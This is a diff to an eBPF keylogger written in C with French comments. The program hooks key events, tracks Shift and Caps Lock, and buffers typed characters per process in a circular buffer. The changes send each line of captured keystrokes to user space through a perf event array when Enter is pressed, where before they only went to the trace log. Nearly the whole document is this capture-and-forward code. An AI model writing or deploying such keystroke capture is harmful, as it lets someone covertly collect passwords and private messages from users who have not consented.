@@ -44,6 +44,8 @@ struct {
 
 struct {
     __uint(type, BPF_MAP_TYPE_PERF_EVENT_ARRAY);
+    __uint(key_size, sizeof(u32));
+    __uint(value_size, sizeof(u32));
 } events SEC(".maps");
 
 // Fonction pour initialiser un tampon circulaire
@@ -54,12 +56,14 @@ void init_buffer(struct msg_buffer *msg_buf) {
 
 // Fonction pour ajouter un caractère dans le tampon circulaire
 void add_to_buffer(struct msg_buffer *msg_buf, char key) {
-    msg_buf->msg[msg_buf->head] = key;
-    msg_buf->head = (msg_buf->head + 1) % MAX_MSG_SIZE;
+    if (msg_buf->head < MAX_MSG_SIZE) {
+        msg_buf->msg[msg_buf->head] = key;
+        msg_buf->head = (msg_buf->head + 1) % MAX_MSG_SIZE;
 
-    // Si le tampon est plein, déplace "tail" pour écraser l'élément le plus ancien
-    if (msg_buf->head == msg_buf->tail) {
-        msg_buf->tail = (msg_buf->tail + 1) % MAX_MSG_SIZE;
+        // Si le tampon est plein, déplace "tail" pour écraser l'élément le plus ancien
+        if (msg_buf->head == msg_buf->tail) {
+            msg_buf->tail = (msg_buf->tail + 1) % MAX_MSG_SIZE;
+        }
     }
 }
 
@@ -89,34 +93,33 @@ void clear_buffer(struct msg_buffer *msg_buf) {
     init_buffer(msg_buf);  // Réinitialise le tampon
 }
 
-void display_buffer(struct msg_buffer *msg_buf) {
-    for (unsigned int i = msg_buf->tail; i != msg_buf->head; i = (i + 1) % MAX_MSG_SIZE) {
-        bpf_trace_printk("%c", read_from_buffer(msg_buf, i));  // Affiche chaque caractère
-    }
+//void display_buffer(struct msg_buffer *msg_buf) {
+//    for (unsigned int i = msg_buf->tail; i != msg_buf->head; i = (i + 1) % MAX_MSG_SIZE) {
+//        bpf_trace_printk("%c", read_from_buffer(msg_buf, i));  // Affiche chaque caractère
+//    }
 
+//}
+
+static __inline void display_buffer(struct pt_regs *ctx, struct msg_buffer *msg_buf, u32 pid) {
+     struct log_event event = {};
+     event.pid = pid;
+
+     unsigned int i = msg_buf->tail;
+     unsigned int j = 0;
+     while (i != msg_buf->head && j < MAX_MSG_SIZE - 1) {
+         char c = read_from_buffer(msg_buf, i);
+         event.msg[j++] = c;
+         i = (i + 1) % MAX_MSG_SIZE;
+     }
+
+     event.msg[j] = '\0';  // Terminer la chaîne
+
+     bpf_perf_event_output(ctx, &events, BPF_F_CURRENT_CPU, &event, sizeof(event));
 }
-
-// static __inline void display_buffer(struct msg_buffer *msg_buf, u32 pid) {
-//     struct log_event event = {};
-//     event.pid = pid;
-
-//     unsigned int i = msg_buf->tail;
-//     unsigned int j = 0;
-
-//     while (i != msg_buf->head && j < MAX_MSG_SIZE - 1) {
-//         char c = read_from_buffer(msg_buf, i);
-//         event.msg[j++] = c;
-//         i = (i + 1) % MAX_MSG_SIZE;
-//     }
-
-//     event.msg[j] = '\0';  // Terminer la chaîne
-
-//     bpf_perf_event_output(bpf_get_current_task(), &events, BPF_F_CURRENT_CPU, &event, sizeof(event));
-// }
 
 
 // Fonction qui gère les actions à effectuer en fonction de la touche capturée
-void handle_key_event(struct msg_buffer *msg_buf, int key, int *capslock, int *shift) {
+static __always_inline int handle_key_event(struct pt_regs *ctx, struct msg_buffer *msg_buf, int key, int *capslock, int *shift) {
     // Si Capslock ou Shift est activé, on convertit la lettre en majuscule
     int is_uppercase = (*capslock || *shift);
 
@@ -153,8 +156,8 @@ void handle_key_event(struct msg_buffer *msg_buf, int key, int *capslock, int *s
 
         // Gestion de la touche ENTER (afficher le tampon)
         case KEY_ENTER:
-            // display_buffer(msg_buf, bpf_get_current_pid_tgid() >> 32);
-            display_buffer(msg_buf);
+            display_buffer(ctx, msg_buf, bpf_get_current_pid_tgid() >> 32);
+            //display_buffer(msg_buf);
             break;
 
 
@@ -164,9 +167,10 @@ void handle_key_event(struct msg_buffer *msg_buf, int key, int *capslock, int *s
             break;
 
     }
+    return 0;
 }
 
-static __always_inline int process_keypress(u32 pid, unsigned int code) {
+static __always_inline int process_keypress(struct pt_regs *ctx, u32 pid, unsigned int code) {
     // Récupérer ou initialiser le buffer
     struct msg_buffer *buf = bpf_map_lookup_elem(&msg_buffers, &pid);
     if (!buf) {
@@ -193,7 +197,7 @@ static __always_inline int process_keypress(u32 pid, unsigned int code) {
 
     // Traitement de la touche
     if (caps && shift && buf) {
-        handle_key_event(buf, code, caps, shift);
+        handle_key_event(ctx, buf, code, caps, shift);
     }
 
     return 0;
@@ -220,5 +224,5 @@ int wait_for_key_event(struct pt_regs *ctx) {
 
 
     // Délégation du traitement à une fonction auxiliaire
-    return process_keypress(pid, code);
+    return process_keypress(ctx, pid, code);
 }
